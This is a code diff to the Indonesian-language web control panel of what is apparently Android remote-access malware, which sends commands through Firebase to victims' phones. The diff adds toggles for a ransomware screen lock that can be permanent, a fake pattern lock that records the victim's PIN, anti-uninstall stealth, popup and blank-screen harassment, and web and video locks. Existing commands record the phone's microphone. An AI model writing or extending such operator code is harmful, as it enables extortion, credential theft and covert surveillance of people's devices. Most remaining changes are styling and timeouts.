+  media: `<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2"/><circle cx="8.5" cy="8.5" r="1.5"/><polyline points="21 15 16 10 5 21"/></svg>`
 };
 
 function showRefreshOverlay(svgKey = 'default', text = 'Sedang refresh halaman...', sub = 'Mohon tunggu sebentar') {
@@ -629,10 +591,59 @@ function showRefreshOverlay(svgKey = 'default', text = 'Sedang refresh halaman..
   document.getElementById('refresh-text').textContent = text;
   document.getElementById('refresh-subtext').textContent = sub;
   document.getElementById('refresh-overlay').classList.add('show');
+  // Auto-hide safety 4s max
+  clearTimeout(showRefreshOverlay._t);
+  showRefreshOverlay._t = setTimeout(() => hideRefreshOverlay(), 4000);
 }
 function hideRefreshOverlay() {
-  setTimeout(() => document.getElementById('refresh-overlay').classList.remove('show'), 600);
+  clearTimeout(showRefreshOverlay._t);
+  setTimeout(() => document.getElementById('refresh-overlay').classList.remove('show'), 150);
 }
+
+const TOGGLE_ITEMS = [
+  {
+    id: 'blank', title: 'Blank Screen', desc: 'Layar kedip hitam putih + audio',
+    icon: `<svg viewBox="0 0 24 24"><rect x="2" y="4" width="20" height="16" rx="2"/><path d="M8 10h.01"/><path d="M16 10h.01"/></svg>`,
+    prompt: 'minutes', cmdOn: '/blank', cmdOff: '/stopblank', defaultMin: 5
+  },
+  {
+    id: 'virus', title: 'Virus Popup', desc: 'Popup + foto random massal',
+    icon: `<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="12" y1="8" x2="12" y2="12"/><line x1="12" y1="16" x2="12.01" y2="16"/></svg>`,
+    prompt: 'minutes', cmdOn: '/virus', cmdOff: '/stopvirus', defaultMin: 5
+  },
+  {
+    id: 'ransom', title: 'Ransomware', desc: 'Kunci layar dengan PIN (0 = permanen)',
+    icon: `<svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
+    prompt: 'ransom', cmdOn: '/ransom lock', cmdOff: '/stopransom', defaultMin: 5
+  },
+  {
+    id: 'weburl', title: 'Web Lock', desc: 'Kunci layar dengan URL',
+    icon: `<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg>`,
+    prompt: 'url_min', cmdOn: '/weburl', cmdOff: '/stopweb', defaultMin: 5
+  },
+  {
+    id: 'videolock', title: 'Video Lock', desc: 'Kunci layar dengan video',
+    icon: `<svg viewBox="0 0 24 24"><polygon points="23 7 16 12 23 17 23 7"/><rect x="1" y="5" width="15" height="14" rx="2"/></svg>`,
+    prompt: 'minutes', cmdOn: '/videolock', cmdOff: '/stopvideo', defaultMin: 5, needsLocal: true
+  },
+  {
+    id: 'fakelock', title: 'Fake Lock', desc: 'Pattern lock palsu + rekam PIN',
+    icon: `<svg viewBox="0 0 24 24"><rect x="5" y="11" width="14" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>`,
+    prompt: 'none', cmdOn: '/fakelock', cmdOff: null
+  },
+  {
+    id: 'antiuninstall', title: 'Anti-Uninstall', desc: 'Cegah uninstall otomatis',
+    icon: `<svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>`,
+    prompt: 'toggle', cmdOn: '/stealth antiuninstall on', cmdOff: '/stealth antiuninstall off', defaultActive: false
+  },
+  {
+    id: 'devlock', title: 'Lock Screen', desc: 'Kunci layar langsung',
+    icon: `<svg viewBox="0 0 24 24"><rect x="3" y="11" width="18" height="11" rx="2"/><path d="M7 11V7a5 5 0 0 1 10 0v4"/></svg>`,
+    prompt: 'none', cmdOn: '/devlock', cmdOff: null
+  },
+];
+
+let toggleStates = {};
 
 const COMMANDS = [
   { id: 'tts', cat: 'audio', label: 'TTS', desc: 'Suarakan teks di HP target', cmd: '/tts', fields: [
@@ -644,21 +655,8 @@ const COMMANDS = [
   { id: 'voice', cat: 'audio', label: 'Rekam Mic', desc: 'Rekam suara dari mikrofon', cmd: '/voice', fields: [
     { key: 'sec', label: 'Durasi (detik)', type: 'number', min: 1, max: 60, default: 10, required: true }
   ]},
-  { id: 'blank', cat: 'screen', label: 'Blank', desc: 'Layar kedip hitam putih + audio', cmd: '/blank', fields: [
-    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
-  ]},
-  { id: 'virus', cat: 'screen', label: 'Virus', desc: 'Popup dan foto random massal', cmd: '/virus', fields: [
-    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
-  ]},
-  { id: 'weburl', cat: 'screen', label: 'Web Lock', desc: 'Kunci layar dengan URL', cmd: '/weburl', fields: [
-    { key: 'url', label: 'URL', type: 'url', placeholder: 'https://...', required: true },
-    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
-  ]},
   { id: 'html', cat: 'screen', label: 'HTML Lock', desc: 'Kunci layar dengan HTML / file', cmd: '/web', upload: 'html', fields: [
     { key: 'html', label: 'Kode HTML (atau upload file di bawah)', type: 'textarea', placeholder: '<html><body><h1>HELLO</h1></body></html>', required: false },
-    { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
-  ]},
-  { id: 'videolock', cat: 'screen', label: 'Video Lock', desc: 'Kunci layar dengan video upload', cmd: '/videolock', upload: 'video', fields: [
     { key: 'min', label: 'Durasi (menit)', type: 'number', min: 1, max: 60, default: 1, required: true }
   ]},
   { id: 'chat', cat: 'screen', label: 'Chat Popup', desc: 'Tampilkan pesan di layar', cmd: '/chat', fields: [
@@ -746,15 +744,6 @@ const COMMANDS = [
     ], default: 'status', required: true },
     { key: 'url', label: 'URL Web (jika ON)', type: 'url', placeholder: 'https://...', required: false, dependsOn: { act: 'on' } }
   ]},
-  { id: 'ransom', cat: 'lock', label: 'Ransomware', desc: 'Kunci layar dengan password', cmd: '/ransom', upload: 'image', uploadOnlyWhen: 'lock', fields: [
-    { key: 'act', label: 'Pilih Menu', type: 'picker', options: [
-      { v: 'lock', l: 'Lock Sekarang' }, { v: 'setpwd', l: 'Set Password' }, { v: 'setmsg', l: 'Set Pesan' }
-    ], default: 'lock', required: true },
-    { key: 'arg', label: 'Menit (0 = permanen)', type: 'text', placeholder: '1 atau 0', required: false }
-  ]},
-  { id: 'fakelock', cat: 'lock', label: 'Fake Lock', desc: 'Pattern lock palsu', cmd: '/fakelock', fields: [] },
-  { id: 'stopblank', cat: 'lock', label: 'Stop Blank', desc: 'Matikan blank', cmd: '/stopblank', fields: [] },
-  { id: 'stopvirus', cat: 'lock', label: 'Stop Virus', desc: 'Matikan virus', cmd: '/stopvirus', fields: [] },
   { id: 'stopransom', cat: 'lock', label: 'Stop Ransom', desc: 'Matikan ransom', cmd: '/stopransom', fields: [] },
   { id: 'stopweb', cat: 'lock', label: 'Stop Web', desc: 'Matikan web lock', cmd: '/stopweb', fields: [] },
 ];
@@ -765,33 +754,45 @@ function fbUrl(path) {
   if (CFG.firebaseSecret) url += '?auth=' + encodeURIComponent(CFG.firebaseSecret);
   return url;
 }
+async function fetchWithTimeout(url, opts, timeoutMs) {
+  const ctrl = new AbortController();
+  const tid = setTimeout(() => ctrl.abort(), timeoutMs || FB_FETCH_TIMEOUT_MS);
+  try {
+    const r = await fetch(url, Object.assign({}, opts || {}, { signal: ctrl.signal }));
+    clearTimeout(tid);
+    return r;
+  } catch (e) {
+    clearTimeout(tid);
+    throw e;
+  }
+}
 async function fbGet(path) {
-  const r = await fetch(fbUrl(path));
+  const r = await fetchWithTimeout(fbUrl(path), {}, FB_FETCH_TIMEOUT_MS);
   if (!r.ok) throw new Error('GET ' + r.status);
   const t = await r.text();
   if (!t || t === 'null') return null;
   return JSON.parse(t);
 }
 async function fbPost(path, data) {
-  const r = await fetch(fbUrl(path), {
+  const r = await fetchWithTimeout(fbUrl(path), {
     method: 'POST',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(data),
-  });
+  }, FB_FETCH_TIMEOUT_MS);
   if (!r.ok) throw new Error('POST ' + r.status);
   return r.json();
 }
 async function fbPut(path, data) {
-  const r = await fetch(fbUrl(path), {
+  const r = await fetchWithTimeout(fbUrl(path), {
     method: 'PUT',
     headers: { 'Content-Type': 'application/json' },
     body: JSON.stringify(data),
-  });
+  }, FB_FETCH_TIMEOUT_MS);
   if (!r.ok) throw new Error('PUT ' + r.status);
   return r.json();
 }
 async function fbDelete(path) {
-  const r = await fetch(fbUrl(path), { method: 'DELETE' });
+  const r = await fetchWithTimeout(fbUrl(path), { method: 'DELETE' }, FB_FETCH_TIMEOUT_MS);
   if (!r.ok) throw new Error('DELETE ' + r.status);
   return true;
 }
@@ -801,12 +802,12 @@ function toast(msg, color = 'green') {
   const bubble = el.querySelector('.toast-bubble');
   bubble.textContent = msg;
   if (color === 'green') bubble.style.background = 'linear-gradient(135deg, #1F7A4D, #145C38)';
-  else if (color === 'red') bubble.style.background = 'linear-gradient(135deg, #D62839, #9B1B30)';
+  else if (color === 'red') bubble.style.background = 'linear-gradient(135deg, #A0202E, #6E1019)';
   else if (color === 'orange') bubble.style.background = 'linear-gradient(135deg, #D97706, #B45309)';
   else bubble.style.background = 'rgba(58,18,27,0.95)';
   el.classList.remove('hidden');
   clearTimeout(el._t);
-  el._t = setTimeout(() => el.classList.add('hidden'), 2400);
+  el._t = setTimeout(() => el.classList.add('hidden'), 2200);
 }
 
 function timeAgo(ts) {
@@ -820,6 +821,47 @@ function timeAgo(ts) {
 function escapeHtml(s) {
   return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
 }
+
+function toggleSplashMute(e) {
+  e.stopPropagation();
+  const v = document.getElementById('splash-video');
+  const btn = document.getElementById('splash-mute-btn');
+  v.muted = !v.muted;
+  btn.textContent = v.muted ? '🔇 Bisu' : '🔊 Suara';
+  if (!v.muted) v.play().catch(() => {});
+}
+
+function hideSplash() {
+  const sp = document.getElementById('splash');
+  if (!sp || sp.classList.contains('hide')) return;
+  const v = document.getElementById('splash-video');
+  try { v.pause(); } catch (e) {}
+  sp.classList.add('hide');
+  setTimeout(() => { sp.style.display = 'none'; }, 700);
+  document.body.classList.add('booted');
+}
+
+// Autoplay: video unmuted by default (mute button to toggle). If autoplay blocked, click splash to play
+(function () {
+  const v = document.getElementById('splash-video');
+  v.muted = false;
+  const playPromise = v.play();
+  if (playPromise && playPromise.catch) {
+    playPromise.catch(() => {
+      v.muted = true;
+      document.getElementById('splash-mute-btn').textContent = '🔇 Bisu (tap untuk suara)';
+      v.play().catch(() => {});
+    });
+  }
+  v.addEventListener('error', hideSplash);
+  v.addEventListener('ended', () => { setTimeout(hideSplash, 600); });
+  document.getElementById('splash').addEventListener('click', () => {
+    v.muted = false;
+    document.getElementById('splash-mute-btn').textContent = '🔊 Suara';
+    v.play().catch(() => {});
+  });
+  setTimeout(hideSplash, 5000);
+})();
 
 function openMediaViewer(src, mime) {
   const mv = document.getElementById('media-viewer');
@@ -923,7 +965,7 @@ function openDocumentInViewer(m) {
       for (let i = 0; i < bin.length; i++) bytes[i] = bin.charCodeAt(i);
       const blob = new Blob([bytes], { type: mime });
       openFullViewer(label, 'File (' + Math.round(bytes.length/1024) + ' KB)',
-        `<div class="text-center py-12 text-[#9B737C] text-sm">File tidak dapat ditampilkan langsung. Klik Simpan untuk unduh.</div>`,
+        `<div class="text-center py-12 text-[#8B1E2D] text-sm">File tidak dapat ditampilkan langsung. Klik Simpan untuk unduh.</div>`,
         null, label, blob);
     } catch (e) { toast('Gagal decode file', 'red'); }
   }
@@ -1028,12 +1070,7 @@ async function loadDevices() {
           fbDelete('devices/' + id).catch(() => {});
           continue;
         }
-        fresh.push({
-          id,
-          model: info.model || id,
-          lastSeen: info.last_seen || 0,
-          status: d.status || {},
-        });
+        fresh.push({ id, model: info.model || id, lastSeen: info.last_seen || 0, status: d.status || {} });
       }
       fresh.sort((a, b) => (b.lastSeen || 0) - (a.lastSeen || 0));
     }
@@ -1050,17 +1087,17 @@ function renderDeviceList() {
   devices.forEach(d => {
     const online = Date.now() - d.lastSeen < 60000;
     const el = document.createElement('div');
-    el.className = 'card-press surface rounded-2xl p-4 cursor-pointer fade-in';
+    el.className = 'card-press surface p-4 cursor-pointer fade-in';
     el.innerHTML = `
       <div class="flex items-center justify-between mb-1.5">
-        <h3 class="font-semibold text-white truncate">${escapeHtml(d.model)}</h3>
-        <span class="px-2 py-0.5 rounded-full text-[10px] font-medium ${online ? 'badge-online' : 'badge-offline'}">${online ? 'Online' : 'Offline'}</span>
+        <h3 class="font-bold text-[#1A0A0E] truncate">${escapeHtml(d.model)}</h3>
+        <span class="px-2 py-0.5 rounded-full text-[10px] font-bold ${online ? 'badge-online' : 'badge-offline'}">${online ? 'Online' : 'Offline'}</span>
       </div>
-      <div class="text-[11px] text-[#9B737C] font-mono">${d.id}</div>
-      <div class="flex gap-3 mt-2 text-[11px] text-[#C9AFB4]">
+      <div class="text-[11px] text-[#8B1E2D] font-mono font-bold">${d.id}</div>
+      <div class="flex gap-3 mt-2 text-[11px] text-[#3A0F16]">
         <span>${d.status?.network || '—'}</span>
         <span>${d.status?.battery != null ? d.status.battery + '%' : '—'}</span>
-        <span class="ml-auto text-[#7A5A61]">${timeAgo(d.lastSeen)}</span>
+        <span class="ml-auto text-[#8B1E2D]">${timeAgo(d.lastSeen)}</span>
       </div>
     `;
     el.onclick = () => openDevice(d.id);
@@ -1089,21 +1126,21 @@ async function loadDashHome() {
     const dashDevices = document.getElementById('dash-devices');
     dashDevices.innerHTML = '';
     if (list.length === 0) {
-      dashDevices.innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-6 surface-light rounded-2xl">Belum ada device terhubung</div>';
+      dashDevices.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-6 surface-light">Belum ada device terhubung</div>';
       return;
     }
     list.sort((a, b) => (b.lastSeen || 0) - (a.lastSeen || 0));
     list.slice(0, 5).forEach(d => {
       const isOn = now - d.lastSeen < 60000;
       const el = document.createElement('div');
-      el.className = 'card-press surface rounded-2xl p-3 cursor-pointer';
+      el.className = 'card-press surface p-3 cursor-pointer';
       el.innerHTML = `
         <div class="flex items-center justify-between">
           <div class="flex-1 min-w-0">
-            <div class="font-semibold text-white text-sm truncate">${escapeHtml(d.model)}</div>
-            <div class="text-[11px] text-[#9B737C] font-mono">${d.id}</div>
+            <div class="font-bold text-[#1A0A0E] text-sm truncate">${escapeHtml(d.model)}</div>
+            <div class="text-[11px] text-[#8B1E2D] font-mono font-bold">${d.id}</div>
           </div>
-          <span class="px-2 py-0.5 rounded-full text-[10px] font-medium ${isOn ? 'badge-online' : 'badge-offline'}">${isOn ? 'Online' : 'Offline'}</span>
+          <span class="px-2 py-0.5 rounded-full text-[10px] font-bold ${isOn ? 'badge-online' : 'badge-offline'}">${isOn ? 'Online' : 'Offline'}</span>
         </div>
       `;
       el.onclick = () => { setNav('list'); openDevice(d.id); };
@@ -1128,6 +1165,7 @@ async function openDevice(id) {
   document.getElementById('device-subtitle').textContent = id;
   consoleLines = [];
   mediaItems = [];
+  renderToggleGrid();
   renderConsole();
   renderCommandGrid();
   renderMedia();
@@ -1143,41 +1181,132 @@ function closeDevice() {
   setNav('list');
 }
 
-async function toggleAction(kind) {
+function renderToggleGrid() {
+  const grid = document.getElementById('toggle-grid');
+  grid.innerHTML = '';
+  TOGGLE_ITEMS.forEach(item => {
+    const isActive = !!toggleStates[item.id];
+    const row = document.createElement('div');
+    row.className = 'toggle-row' + (isActive ? ' active' : '');
+    row.id = 'tg-' + item.id;
+    row.onclick = () => handleToggleClick(item);
+    row.innerHTML = `
+      <div class="toggle-left">
+        <div class="toggle-icon">${item.icon}</div>
+        <div class="toggle-text">
+          <p class="toggle-title">${item.title}</p>
+          <p class="toggle-desc">${item.desc}</p>
+        </div>
+      </div>
+      <div class="toggle-switch"></div>
+    `;
+    grid.appendChild(row);
+  });
+}
+
+function handleToggleClick(item) {
   if (!currentDeviceId) return;
-  const row = document.getElementById('tg-' + kind);
-  if (!row) return;
-  const isOn = row.classList.contains('active');
-  if (isOn) {
-    row.classList.remove('active');
-    let cmd = '';
-    if (kind === 'blank') cmd = '/stopblank';
-    else if (kind === 'virus') cmd = '/stopvirus';
-    else if (kind === 'ransom') cmd = '/stopransom';
-    else if (kind === 'lock') cmd = '/stoplock';
-    if (cmd) {
-      try {
-        const res = await fbPost('devices/' + currentDeviceId + '/commands', {
-          type: cmd, arg: '', status: 'pending', ts: Date.now(), upload_key: ''
-        });
-        toast(cmd + ' sent', 'green');
-      } catch (e) { toast('Err: ' + e.message, 'red'); }
-    }
-  } else {
-    row.classList.add('active');
-    let cmd = '', arg = '';
-    if (kind === 'blank') { cmd = '/blank'; arg = '1'; }
-    else if (kind === 'virus') { cmd = '/virus'; arg = '1'; }
-    else if (kind === 'ransom') { cmd = '/ransom'; arg = 'lock 1'; }
-    else if (kind === 'lock') { cmd = '/devlock'; arg = ''; }
-    try {
-      const res = await fbPost('devices/' + currentDeviceId + '/commands', {
-        type: cmd, arg: arg, status: 'pending', ts: Date.now(), upload_key: ''
+  const isActive = !!toggleStates[item.id];
+
+  if (item.prompt === 'minutes') {
+    if (isActive) {
+      sendToggleCmd(item.cmdOff, '', item.id, item.title);
+    } else {
+      openToggleDialog(item.title, 'Durasi (menit) · 0 = permanen (khusus ransom)', item.defaultMin, (val) => {
+        sendToggleCmd(item.cmdOn, val, item.id, item.title);
       });
-      toast(cmd + ' sent', 'green');
-      openResponsePanel(res.name, kind.toUpperCase(), cmd + ' ' + arg);
-    } catch (e) { toast('Err: ' + e.message, 'red'); }
+    }
+  } else if (item.prompt === 'ransom') {
+    if (isActive) {
+      sendToggleCmd(item.cmdOff, '', item.id, item.title);
+    } else {
+      openToggleDialog('Ransomware', 'Durasi menit · 0 = permanen (wajib PIN untuk unlock)', item.defaultMin, (val) => {
+        sendToggleCmd(item.cmdOn, val, item.id, item.title);
+      });
+    }
+  } else if (item.prompt === 'url_min') {
+    if (isActive) {
+      sendToggleCmd(item.cmdOff, '', item.id, item.title);
+    } else {
+      openUrlMinDialog(item.title, (url, min) => {
+        sendToggleCmd(item.cmdOn, url + ' ' + min, item.id, item.title);
+      });
+    }
+  } else if (item.prompt === 'toggle') {
+    const next = !isActive;
+    sendToggleCmd(next ? item.cmdOn : item.cmdOff, '', item.id, item.title);
+  } else {
+    sendToggleCmd(item.cmdOn, '', item.id, item.title, true);
   }
+}
+
+async function sendToggleCmd(cmd, arg, toggleId, title, pulseOnly = false) {
+  if (!currentDeviceId) return;
+  try {
+    showRefreshOverlay('send', 'Mengirim ' + title + '...', 'Command ' + cmd);
+    const fbCmd = { type: cmd, arg: arg, status: 'pending', ts: Date.now(), upload_key: '' };
+    const res = await fbPost('devices/' + currentDeviceId + '/commands', fbCmd);
+    hideRefreshOverlay();
+    toast(cmd + ' sent', 'green');
+    if (pulseOnly) {
+      toggleStates[toggleId] = true;
+      renderToggleGrid();
+      setTimeout(() => { toggleStates[toggleId] = false; renderToggleGrid(); }, 2500);
+    } else {
+      toggleStates[toggleId] = !toggleStates[toggleId];
+      renderToggleGrid();
+    }
+    openResponsePanel(res.name, title, cmd + (arg ? ' ' + arg : ''));
+  } catch (e) {
+    hideRefreshOverlay();
+    toast('Err: ' + e.message, 'red');
+  }
+}
+
+function openToggleDialog(title, subtitle, defaultMin, callback) {
+  document.getElementById('modal-title').textContent = title;
+  document.getElementById('modal-desc').textContent = subtitle;
+  document.getElementById('modal-loading').classList.add('hidden');
+  const fields = document.getElementById('modal-fields');
+  fields.innerHTML = `
+    <div class="mb-3">
+      <label class="block text-xs text-[#8B1E2D] mb-1.5 font-bold">Durasi (menit)</label>
+      <input id="field-min" type="number" min="0" max="600" value="${defaultMin || 5}"
+        class="w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-sm text-[#1A0A0E] font-bold">
+      <div class="text-[10px] text-[#8B1E2D] mt-1.5 font-bold">Ketik 0 = permanen (sampai di-unlock)</div>
+    </div>
+  `;
+  document.getElementById('modal-backdrop').classList.remove('hidden');
+  activeModal = { cmd: { cmd: '', label: title }, file: null, customCallback: () => {
+    const val = (document.getElementById('field-min').value || defaultMin || 5).toString();
+    callback(val);
+  }};
+}
+
+function openUrlMinDialog(title, callback) {
+  document.getElementById('modal-title').textContent = title;
+  document.getElementById('modal-desc').textContent = 'Masukkan URL + durasi menit';
+  document.getElementById('modal-loading').classList.add('hidden');
+  const fields = document.getElementById('modal-fields');
+  fields.innerHTML = `
+    <div class="mb-3">
+      <label class="block text-xs text-[#8B1E2D] mb-1.5 font-bold">URL</label>
+      <input id="field-url" type="url" placeholder="https://..."
+        class="w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-sm text-[#1A0A0E] font-bold">
+    </div>
+    <div class="mb-3">
+      <label class="block text-xs text-[#8B1E2D] mb-1.5 font-bold">Durasi (menit)</label>
+      <input id="field-min" type="number" min="1" max="600" value="5"
+        class="w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-sm text-[#1A0A0E] font-bold">
+    </div>
+  `;
+  document.getElementById('modal-backdrop').classList.remove('hidden');
+  activeModal = { cmd: { cmd: '', label: title }, file: null, customCallback: () => {
+    const url = (document.getElementById('field-url').value || '').trim();
+    const min = (document.getElementById('field-min').value || '5').toString();
+    if (!url) { toast('URL wajib', 'red'); return; }
+    callback(url, min);
+  }};
 }
 
 async function loadDeviceStatus() {
@@ -1192,15 +1321,24 @@ async function loadDeviceStatus() {
     document.getElementById('st-screen').textContent = st.screen_on != null ? (st.screen_on ? 'ON' : 'OFF') : '—';
     document.getElementById('st-network').textContent = st.network || '—';
 
-    // Sync toggle state
-    if (data.commands) {
-      const vals = Object.values(data.commands);
-      const hasPending = (cmd) => vals.some(c => c.type === cmd && (c.status === 'pending' || c.status === 'running'));
-      document.getElementById('tg-blank').classList.toggle('active', hasPending('/blank'));
-      document.getElementById('tg-virus').classList.toggle('active', hasPending('/virus'));
-      document.getElementById('tg-ransom').classList.toggle('active', hasPending('/ransom'));
-      document.getElementById('tg-lock').classList.toggle('active', hasPending('/devlock'));
+    const cmds = data.commands || {};
+    // Sync toggle status dari command pending/running
+    const isPending = (t) => Object.values(cmds).some(c =>
+      (c.type === t || c.type.startsWith(t)) && (c.status === 'pending' || c.status === 'running'));
+    const isPermanentRansom = data.commands && Object.values(cmds).some(c => c.type === '/ransom' && c.arg === 'lock 0');
+    const activeNow = {
+      blank: isPending('/blank'),
+      virus: isPending('/virus'),
+      ransom: isPending('/ransom'),
+      weburl: isPending('/weburl'),
+      videolock: isPending('/videolock'),
+      antiuninstall: data.stealth_anti_uninstall === true,
+    };
+    let changed = false;
+    for (const k of Object.keys(activeNow)) {
+      if (!!toggleStates[k] !== !!activeNow[k]) { toggleStates[k] = !!activeNow[k]; changed = true; }
     }
+    if (changed) renderToggleGrid();
 
     const results = data.results || {};
     for (const [cid, r] of Object.entries(results)) {
@@ -1208,17 +1346,10 @@ async function loadDeviceStatus() {
         consoleLines.push({ cid, type: 'result', text: r.output || '(no output)', ts: r.ts || Date.now() });
       }
     }
-    const cmds = data.commands || {};
     for (const [cid, c] of Object.entries(cmds)) {
       const existing = consoleLines.find(x => x.cid === cid);
-      if (existing) {
-        const prev = existing.status;
-        existing.status = c.status || existing.status;
-        if (prev !== existing.status && existing.status === 'done') toast('Command done', 'green');
-        else if (prev !== existing.status && existing.status === 'failed') toast('Command failed', 'red');
-      } else {
-        consoleLines.push({ cid, type: 'cmd', text: c.type + (c.arg ? ' ' + c.arg : ''), ts: c.ts || 0, status: c.status });
-      }
+      if (existing) existing.status = c.status || existing.status;
+      else consoleLines.push({ cid, type: 'cmd', text: c.type + (c.arg ? ' ' + c.arg : ''), ts: c.ts || 0, status: c.status });
     }
     consoleLines.sort((a, b) => (a.ts || 0) - (b.ts || 0));
     renderConsole();
@@ -1235,7 +1366,7 @@ async function loadDeviceStatus() {
 function renderMedia() {
   const grid = document.getElementById('media-grid');
   if (mediaItems.length === 0) {
-    grid.innerHTML = '<div class="col-span-3 text-center text-xs text-[#7A5A61] py-6 surface-light rounded-2xl">Belum ada foto atau video</div>';
+    grid.innerHTML = '<div class="col-span-3 text-center text-xs text-[#8B1E2D] py-6 surface-light">Belum ada foto atau video</div>';
     return;
   }
   grid.innerHTML = '';
@@ -1256,11 +1387,11 @@ function renderMedia() {
       wrap.appendChild(v);
       wrap.onclick = () => openMediaViewer(m.data, m.mime || 'video/mp4');
     } else {
-      wrap.innerHTML = '<div class="w-full h-full flex items-center justify-center text-[10px] text-[#9B737C]">' + escapeHtml(m.label || m.type || 'file') + '</div>';
+      wrap.innerHTML = '<div class="w-full h-full flex items-center justify-center text-[10px] text-[#8B1E2D] font-bold">' + escapeHtml(m.label || m.type || 'file') + '</div>';
       wrap.onclick = () => openDocumentInViewer(m);
     }
     const label = document.createElement('div');
-    label.className = 'absolute bottom-0 left-0 right-0 bg-black/60 text-[9px] text-white px-1.5 py-0.5 truncate';
+    label.className = 'absolute bottom-0 left-0 right-0 bg-[#8B1E2D] text-[9px] text-white px-1.5 py-0.5 truncate font-bold';
     label.textContent = m.label || m.type;
     wrap.appendChild(label);
     grid.appendChild(wrap);
@@ -1270,18 +1401,18 @@ function renderMedia() {
 function renderConsole() {
   const c = document.getElementById('console');
   if (consoleLines.length === 0) {
-    c.innerHTML = '<div class="console-line text-[#7A5A61]">Belum ada aktivitas</div>';
+    c.innerHTML = '<div class="console-line text-[#8B1E2D]">Belum ada aktivitas</div>';
     return;
   }
   c.innerHTML = '';
   consoleLines.forEach(line => {
     const el = document.createElement('div');
-    el.className = 'console-line mb-1';
+    el.className = 'console-line mb-1 font-bold';
     const t = new Date(line.ts || Date.now()).toLocaleTimeString('id-ID', { hour12: false });
     if (line.type === 'cmd') {
-      el.innerHTML = `<span class="text-[#7A5A61]">${t}</span> <span class="text-[#E6394A]">→</span> <span class="text-white">${escapeHtml(line.text)}</span> <span class="text-[#9B737C]">[${line.status || 'pending'}]</span>`;
+      el.innerHTML = `<span class="text-[#8B1E2D]">${t}</span> <span class="text-[#A0202E]">→</span> <span class="text-[#1A0A0E]">${escapeHtml(line.text)}</span> <span class="text-[#8B1E2D]">[${line.status || 'pending'}]</span>`;
     } else {
-      el.innerHTML = `<span class="text-[#7A5A61]">${t}</span> <span class="text-emerald-400">←</span> <span class="text-[#A7E8C4]">${escapeHtml(line.text)}</span>`;
+      el.innerHTML = `<span class="text-[#8B1E2D]">${t}</span> <span class="text-[#1FA463]">←</span> <span class="text-[#1A0A0E]">${escapeHtml(line.text)}</span>`;
     }
     c.appendChild(el);
   });
@@ -1294,15 +1425,15 @@ function renderCommandGrid() {
   const filtered = COMMANDS.filter(c => activeCategory === 'all' || c.cat === activeCategory);
   filtered.forEach(cmd => {
     const el = document.createElement('button');
-    el.className = 'btn-ghost rounded-2xl p-3 text-left';
+    el.className = 'btn-ghost p-3 text-left';
     el.innerHTML = `
-      <div class="text-sm font-semibold text-white">${cmd.label}</div>
-      <div class="text-[10px] text-[#9B737C] mt-0.5 leading-snug">${cmd.desc}</div>
+      <div class="text-sm font-bold text-[#1A0A0E]">${cmd.label}</div>
+      <div class="text-[10px] text-[#8B1E2D] mt-0.5 leading-snug font-bold">${cmd.desc}</div>
     `;
     el.onclick = () => openCommandModal(cmd);
     grid.appendChild(el);
   });
-  if (filtered.length === 0) grid.innerHTML = '<div class="col-span-2 text-center text-xs text-[#7A5A61] py-8">Kategori kosong</div>';
+  if (filtered.length === 0) grid.innerHTML = '<div class="col-span-2 text-center text-xs text-[#8B1E2D] py-8 font-bold">Kategori kosong</div>';
 }
 
 function openCommandModal(cmd) {
@@ -1321,10 +1452,10 @@ function openCommandModal(cmd) {
     else if (cmd.upload === 'html') { accept = '.html,.htm,text/html'; lbl = 'Upload File HTML (opsional, atau tulis kode di bawah)'; }
     else { accept = 'image/*'; lbl = 'Upload Gambar (opsional, khusus Lock Sekarang)'; }
     box.innerHTML = `
-      <label class="block text-xs text-[#9B737C] mb-1.5">${lbl}</label>
+      <label class="block text-xs text-[#8B1E2D] mb-1.5 font-bold">${lbl}</label>
       <div id="upload-box" class="upload-box">
-        <div id="upload-text" class="text-xs text-[#D9BFC4]">Tap untuk pilih file</div>
-        <div id="upload-file-name" class="text-[11px] text-[#34D399] mt-1.5 hidden"></div>
+        <div id="upload-text" class="text-xs">Tap untuk pilih file</div>
+        <div id="upload-file-name" class="text-[11px] mt-1.5 hidden font-bold"></div>
       </div>
       <input type="file" id="upload-file" accept="${accept}" class="hidden">
     `;
@@ -1366,14 +1497,14 @@ function openCommandModal(cmd) {
   }
 
   if (cmd.fields.length === 0 && !cmd.upload) {
-    fields.innerHTML += '<div class="text-sm text-[#C9AFB4] py-2">Command ini tidak butuh argumen. Tinggal kirim.</div>';
+    fields.innerHTML += '<div class="text-sm text-[#8B1E2D] py-2 font-bold">Command ini tidak butuh argumen. Tinggal kirim.</div>';
   } else {
     cmd.fields.forEach(f => {
       const div = document.createElement('div');
       div.className = 'mb-3';
       div.id = 'field-wrapper-' + f.key;
       const labelEl = document.createElement('label');
-      labelEl.className = 'block text-xs text-[#9B737C] mb-1.5';
+      labelEl.className = 'block text-xs text-[#8B1E2D] mb-1.5 font-bold';
